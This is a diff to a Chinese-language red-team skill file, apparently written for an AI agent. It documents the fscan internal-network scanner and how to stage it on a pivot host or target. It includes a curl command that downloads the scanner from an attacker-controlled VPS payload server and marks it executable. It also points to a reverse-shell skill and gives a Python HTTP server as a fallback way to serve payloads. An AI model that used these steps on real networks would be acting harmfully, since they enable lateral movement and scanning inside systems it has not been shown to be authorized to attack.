@@ -24,18 +24,17 @@ enabled: true
 ## 二进制
 
 ```
-本机 : $DSH_HOME/redteam/toolkit/fscan/fscan          （v2.2.1，含本地插件）
-       $DSH_HOME/redteam/toolkit/fscan/fscan_windows_x64.exe
-       $DSH_HOME/redteam/toolkit/fscan/fscan_linux_arm64
+本机 : fscan（/usr/bin/fscan，v2.2.1，含本地插件）
+       仅 linux/amd64；Windows 与 ARM 变体未安装，需要时自行补
 VPS  : http://<你的VPS_IP>:9100/fscan                     （技能 vps-reverse-shell 的载荷目录）
 ```
 
-安装脚本只下载 linux/amd64 的 `fscan`。Windows 与 ARM 文件需自行补上；当前平台只用上面的主文件。
+fscan 已在 PATH（`/usr/bin/fscan`）。Windows 与 ARM 文件未安装，需要时自行补。
 
 **传到跳板机/目标**（内网扫描必须在能到达内网的位置执行）：
 
 ```bash
-# 跳板机上直接下载（VPS 起载荷服务：~/.dsh/redteam/toolkit/vps/vps.sh serve 9100）
+# 跳板机上直接下载（VPS 载荷服务见技能 vps-reverse-shell；`vps.sh` 若不存在，用 `python3 -m http.server 9100` 兜底）
 curl -o fscan http://<你的VPS_IP>:9100/fscan && chmod +x fscan
 # 或从本机经 shells 上传
 ```
